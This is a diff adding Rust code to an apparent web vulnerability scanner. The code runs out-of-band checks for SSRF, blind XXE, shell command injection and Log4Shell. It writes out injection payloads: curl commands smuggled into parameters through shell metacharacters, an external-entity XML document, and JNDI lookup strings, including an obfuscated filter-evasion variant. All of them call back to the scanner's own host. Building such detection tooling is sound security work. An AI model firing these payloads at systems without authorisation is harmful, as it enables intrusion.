@@ -1,0 +1,532 @@
+//! Blind / out-of-band checks (Phase 3).
+//!
+//! These probes cannot be confirmed from the response body. Each check mints
+//! unique OAST payloads, injects them into every plausible sink, then waits
+//! once for callbacks. Anything that arrives after the wait window is picked
+//! up by the runner's late-correlation pass.
+//!
+//! All four checks are `CheckScope::Request`: they fan out over
+//! `ctx.insertion_points`, and a single wait amortises the callback timeout
+//! across every probe in the request.
+
+use std::collections::HashMap;
+
+use vane_core::active::{ActiveCheck, ActiveCheckContext};
+use vane_core::http::HttpExchange;
+use vane_core::issue::{Confidence, Finding};
+use vane_core::oast::{OastPayload, OastSpec};
+use vane_core::task::CheckScope;
+use vane_core::{InsertionKind, InsertionPoint, Phase};
+
+pub fn all_blind_checks() -> Vec<Box<dyn ActiveCheck>> {
+    vec![
+        Box::new(SsrfOast),
+        Box::new(BlindXxe),
+        Box::new(BlindCmdInjection),
+        Box::new(Log4ShellJndi),
+    ]
+}
+
+/// One injected probe: payload id, parameter name, and the request/response.
+struct Probe {
+    id: String,
+    parameter: String,
+    exchange: HttpExchange,
+}
+
+/// Encode `value` for the insertion point's syntax. JSON string values include
+/// their quotes in the range, so payloads there must be re-quoted.
+fn encode_for(ip: &InsertionPoint, value: &str) -> Vec<u8> {
+    match ip.kind {
+        InsertionKind::ParamJson => {
+            let escaped = value.replace('\\', "\\\\").replace('"', "\\\"");
+            format!("\"{escaped}\"").into_bytes()
+        }
+        _ => value.as_bytes().to_vec(),
+    }
+}
+
+/// Parameter names and values that typically carry a URL / host the server
+/// will fetch. Kept deliberately broad; the callback is what decides.
+fn url_like(ip: &InsertionPoint) -> bool {
+    const NAMES: &[&str] = &[
+        "url",
+        "uri",
+        "link",
+        "href",
+        "src",
+        "source",
+        "dest",
+        "destination",
+        "redirect",
+        "redirect_url",
+        "redirect_uri",
+        "return",
+        "returnurl",
+        "next",
+        "target",
+        "callback",
+        "callback_url",
+        "webhook",
+        "feed",
+        "proxy",
+        "host",
+        "site",
+        "domain",
+        "image",
+        "img",
+        "avatar",
+        "file",
+        "fetch",
+        "u",
+        "to",
+        "page",
+    ];
+    let name = ip.name.to_ascii_lowercase();
+    if NAMES
+        .iter()
+        .any(|n| name == *n || name.ends_with(&format!("_{n}")))
+    {
+        return true;
+    }
+    let value = String::from_utf8_lossy(&ip.base_value).to_ascii_lowercase();
+    value.starts_with("http://") || value.starts_with("https://") || value.starts_with("//")
+}
+
+fn oast_spec(
+    ctx: &ActiveCheckContext<'_>,
+    issue_def_id: u32,
+    parameter: &str,
+    detail: String,
+) -> OastSpec {
+    OastSpec {
+        issue_def_id,
+        url: ctx.exchange.request.url.to_string(),
+        parameter: Some(parameter.to_string()),
+        detail,
+    }
+}
+
+/// Wait once for any of the probes to fire, then build findings.
+async fn correlate(
+    ctx: &ActiveCheckContext<'_>,
+    issue_def_id: u32,
+    probes: Vec<Probe>,
+    detail: &str,
+) -> Vec<Finding> {
+    let Some(oast) = ctx.oast else {
+        return vec![];
+    };
+    if probes.is_empty() {
+        return vec![];
+    }
+    let ids: Vec<String> = probes.iter().map(|p| p.id.clone()).collect();
+    let hits = oast.wait_any(&ids, oast.timeout()).await;
+    let by_id: HashMap<&str, &Probe> = probes.iter().map(|p| (p.id.as_str(), p)).collect();
+
+    let mut findings = Vec::new();
+    for (id, interactions) in hits {
+        let Some(probe) = by_id.get(id.as_str()) else {
+            continue;
+        };
+        let protocols: Vec<String> = interactions
+            .iter()
+            .map(|i| format!("{} {}", i.protocol, i.detail))
+            .collect();
+        let mut f = ctx.finding(
+            issue_def_id,
+            format!(
+                "Parameter '{}' triggered an out-of-band callback ({}). {detail}",
+                probe.parameter,
+                protocols.join("; ")
+            ),
+            Confidence::Certain,
+        );
+        f.parameter = Some(probe.parameter.clone());
+        f.evidence = vec![ctx.exchange.clone(), probe.exchange.clone()];
+        f.oast = interactions;
+        findings.push(f);
+    }
+    findings
+}
+
+// ------------------------------------------------------------------- SSRF
+
+struct SsrfOast;
+
+impl ActiveCheck for SsrfOast {
+    fn id(&self) -> &'static str {
+        "ssrf.oast"
+    }
+    fn phase(&self) -> Phase {
+        Phase::A2
+    }
+    fn scope(&self) -> CheckScope {
+        CheckScope::Request
+    }
+    fn issue_def_id(&self) -> u32 {
+        3146256
+    }
+    fn uses_oast(&self) -> bool {
+        true
+    }
+
+    fn run<'a>(
+        &'a self,
+        ctx: &'a ActiveCheckContext<'a>,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Vec<Finding>> + Send + 'a>> {
+        Box::pin(async move {
+            let Some(oast) = ctx.oast else {
+                return vec![];
+            };
+            let base = &ctx.exchange.request;
+            let mut probes = Vec::new();
+
+            for ip in ctx.insertion_points {
+                if !url_like(ip) {
+                    continue;
+                }
+                let payload = oast.mint(oast_spec(
+                    ctx,
+                    self.issue_def_id(),
+                    &ip.name,
+                    "The server fetched an attacker-supplied URL.".into(),
+                ));
+                let request = ip.build_request(base, &encode_for(ip, &payload.url));
+                let Ok(response) = ctx.http.send(request.clone()).await else {
+                    continue;
+                };
+                probes.push(Probe {
+                    id: payload.id,
+                    parameter: ip.name.clone(),
+                    exchange: HttpExchange::observed(request, response),
+                });
+            }
+
+            correlate(
+                ctx,
+                self.issue_def_id(),
+                probes,
+                "The application performed a server-side request to the callback host.",
+            )
+            .await
+        })
+    }
+}
+
+// -------------------------------------------------------------------- XXE
+
+struct BlindXxe;
+
+fn looks_like_xml(ctx: &ActiveCheckContext<'_>) -> bool {
+    let req = &ctx.exchange.request;
+    let content_type = req
+        .header("content-type")
+        .unwrap_or("")
+        .to_ascii_lowercase();
+    content_type.contains("xml")
+        || String::from_utf8_lossy(req.body())
+            .trim_start()
+            .starts_with('<')
+}
+
+impl ActiveCheck for BlindXxe {
+    fn id(&self) -> &'static str {
+        "xxe.oast"
+    }
+    fn phase(&self) -> Phase {
+        Phase::A2
+    }
+    fn scope(&self) -> CheckScope {
+        CheckScope::Request
+    }
+    fn issue_def_id(&self) -> u32 {
+        1049600
+    }
+    fn uses_oast(&self) -> bool {
+        true
+    }
+
+    fn run<'a>(
+        &'a self,
+        ctx: &'a ActiveCheckContext<'a>,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Vec<Finding>> + Send + 'a>> {
+        Box::pin(async move {
+            let Some(oast) = ctx.oast else {
+                return vec![];
+            };
+            if !looks_like_xml(ctx) {
+                return vec![];
+            }
+            let base = &ctx.exchange.request;
+            let mut probes = Vec::new();
+
+            // One payload per whole-body insertion point. The entity is both
+            // defined and referenced so a parser that resolves it must fetch.
+            for ip in ctx
+                .insertion_points
+                .iter()
+                .filter(|ip| ip.kind == InsertionKind::EntireBody)
+            {
+                let payload = oast.mint(oast_spec(
+                    ctx,
+                    self.issue_def_id(),
+                    &ip.name,
+                    "The XML parser resolved an external entity.".into(),
+                ));
+                let document = format!(
+                    "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n\
+                     <!DOCTYPE vane [ <!ENTITY vane SYSTEM \"{}\"> ]>\n\
+                     <vane>&vane;</vane>",
+                    payload.url
+                );
+                let request = ip.build_request(base, document.as_bytes());
+                let Ok(response) = ctx.http.send(request.clone()).await else {
+                    continue;
+                };
+                probes.push(Probe {
+                    id: payload.id,
+                    parameter: ip.name.clone(),
+                    exchange: HttpExchange::observed(request, response),
+                });
+            }
+
+            correlate(
+                ctx,
+                self.issue_def_id(),
+                probes,
+                "An XML external entity caused the parser to fetch the callback URL.",
+            )
+            .await
+        })
+    }
+}
+
+// -------------------------------------------------------- command injection
+
+struct BlindCmdInjection;
+
+impl ActiveCheck for BlindCmdInjection {
+    fn id(&self) -> &'static str {
+        "cmdi.oast"
+    }
+    fn phase(&self) -> Phase {
+        Phase::A3
+    }
+    fn scope(&self) -> CheckScope {
+        CheckScope::Request
+    }
+    fn issue_def_id(&self) -> u32 {
+        1048832
+    }
+    fn uses_oast(&self) -> bool {
+        true
+    }
+
+    fn run<'a>(
+        &'a self,
+        ctx: &'a ActiveCheckContext<'a>,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Vec<Finding>> + Send + 'a>> {
+        Box::pin(async move {
+            let Some(oast) = ctx.oast else {
+                return vec![];
+            };
+            let base = &ctx.exchange.request;
+            let mut probes = Vec::new();
+
+            for ip in ctx.insertion_points {
+                if matches!(
+                    ip.kind,
+                    InsertionKind::EntireBody | InsertionKind::UrlPathFilename
+                ) {
+                    continue;
+                }
+                let payload = oast.mint(oast_spec(
+                    ctx,
+                    self.issue_def_id(),
+                    &ip.name,
+                    "A shell metacharacter caused command execution.".into(),
+                ));
+                // Two syntaxes with the same canary; one callback proves it.
+                for value in [
+                    format!(";curl {};", payload.url),
+                    format!("|curl {}|", payload.url),
+                ] {
+                    let request = ip.build_request(base, &encode_for(ip, &value));
+                    if let Ok(response) = ctx.http.send(request.clone()).await {
+                        probes.push(Probe {
+                            id: payload.id.clone(),
+                            parameter: ip.name.clone(),
+                            exchange: HttpExchange::observed(request, response),
+                        });
+                    }
+                }
+            }
+
+            correlate(
+                ctx,
+                self.issue_def_id(),
+                probes,
+                "Injected shell metacharacters executed a curl callback.",
+            )
+            .await
+        })
+    }
+}
+
+// -------------------------------------------------------- Log4Shell / JNDI
+
+struct Log4ShellJndi;
+
+const JNDI_HEADERS: &[&str] = &["user-agent", "referer", "x-forwarded-for"];
+
+impl ActiveCheck for Log4ShellJndi {
+    fn id(&self) -> &'static str {
+        "log4shell.jndi"
+    }
+    fn phase(&self) -> Phase {
+        Phase::A3
+    }
+    fn scope(&self) -> CheckScope {
+        CheckScope::Request
+    }
+    fn issue_def_id(&self) -> u32 {
+        3146240
+    }
+    fn uses_oast(&self) -> bool {
+        true
+    }
+
+    fn run<'a>(
+        &'a self,
+        ctx: &'a ActiveCheckContext<'a>,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Vec<Finding>> + Send + 'a>> {
+        Box::pin(async move {
+            let Some(oast) = ctx.oast else {
+                return vec![];
+            };
+            let base = &ctx.exchange.request;
+            let mut probes: Vec<Probe> = Vec::new();
+
+            // Header sinks first (where JNDI lookups classically land), then
+            // every derived parameter.
+            let candidates: Vec<&InsertionPoint> = ctx
+                .insertion_points
+                .iter()
+                .filter(|ip| {
+                    (ip.kind == InsertionKind::Header
+                        && JNDI_HEADERS.iter().any(|h| ip.name.eq_ignore_ascii_case(h)))
+                        || !matches!(
+                            ip.kind,
+                            InsertionKind::Header
+                                | InsertionKind::EntireBody
+                                | InsertionKind::UrlPathFilename
+                        )
+                })
+                .collect();
+
+            for ip in candidates {
+                let payload: OastPayload = oast.mint(oast_spec(
+                    ctx,
+                    self.issue_def_id(),
+                    &ip.name,
+                    "A log message contained a JNDI lookup expression.".into(),
+                ));
+                for expression in [
+                    format!("${{jndi:ldap://{}/a}}", payload.domain),
+                    format!("${{${{lower:j}}ndi:ldap://{}/a}}", payload.domain),
+                ] {
+                    let request = ip.build_request(base, &encode_for(ip, &expression));
+                    if let Ok(response) = ctx.http.send(request.clone()).await {
+                        probes.push(Probe {
+                            id: payload.id.clone(),
+                            parameter: ip.name.clone(),
+                            exchange: HttpExchange::observed(request, response),
+                        });
+                    }
+                }
+            }
+
+            correlate(
+                ctx,
+                self.issue_def_id(),
+                probes,
+                "A JNDI lookup expression was evaluated, producing a DNS/HTTP callback.",
+            )
+            .await
+        })
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use bytes::Bytes;
+
+    fn ip(name: &str, value: &str) -> InsertionPoint {
+        InsertionPoint {
+            kind: InsertionKind::ParamUrl,
+            name: name.into(),
+            base_value: value.as_bytes().to_vec(),
+            range: 0..0,
+        }
+    }
+
+    #[test]
+    fn url_heuristics() {
+        assert!(url_like(&ip("url", "x")));
+        assert!(url_like(&ip("redirect_url", "x")));
+        assert!(url_like(&ip("anything", "http://x")));
+        assert!(!url_like(&ip("name", "ada")));
+    }
+
+    #[test]
+    fn json_payloads_are_quoted() {
+        let json_ip = InsertionPoint {
+            kind: InsertionKind::ParamJson,
+            name: "url".into(),
+            base_value: b"\"x\"".to_vec(),
+            range: 0..0,
+        };
+        assert_eq!(encode_for(&json_ip, "a\"b"), b"\"a\\\"b\"".to_vec());
+        assert_eq!(encode_for(&ip("url", "x"), "plain"), b"plain".to_vec());
+    }
+
+    #[test]
+    fn xml_detection_reads_content_type_and_body() {
+        use vane_core::http::{HttpExchange, Request, Response, ResponseMeta};
+        let url: url::Url = "http://t.test/x".parse().unwrap();
+        let req = Request::from_raw(
+            url.clone(),
+            Bytes::from_static(
+                b"POST /x HTTP/1.1\r\nHost: t.test\r\nContent-Type: application/xml\r\n\r\n<a/>",
+            ),
+        );
+        let resp = Response::from_raw(
+            Bytes::from_static(b"HTTP/1.1 200 OK\r\n\r\n"),
+            ResponseMeta::unmeasured(),
+        );
+        let exchange = HttpExchange::observed(req, resp);
+        struct NoHttp;
+        impl vane_core::active::AuditHttp for NoHttp {
+            fn send<'b>(
+                &'b self,
+                _request: Request,
+            ) -> std::pin::Pin<
+                Box<dyn std::future::Future<Output = anyhow::Result<Response>> + Send + 'b>,
+            > {
+                Box::pin(async { anyhow::bail!("unused") })
+            }
+        }
+        let catalog = crate::catalog::TomlCatalog::embedded();
+        let ctx = ActiveCheckContext {
+            exchange: &exchange,
+            insertion_point: None,
+            insertion_points: &[],
+            catalog: &catalog,
+            http: &NoHttp,
+            oast: None,
+        };
+        assert!(looks_like_xml(&ctx));
+    }
+}
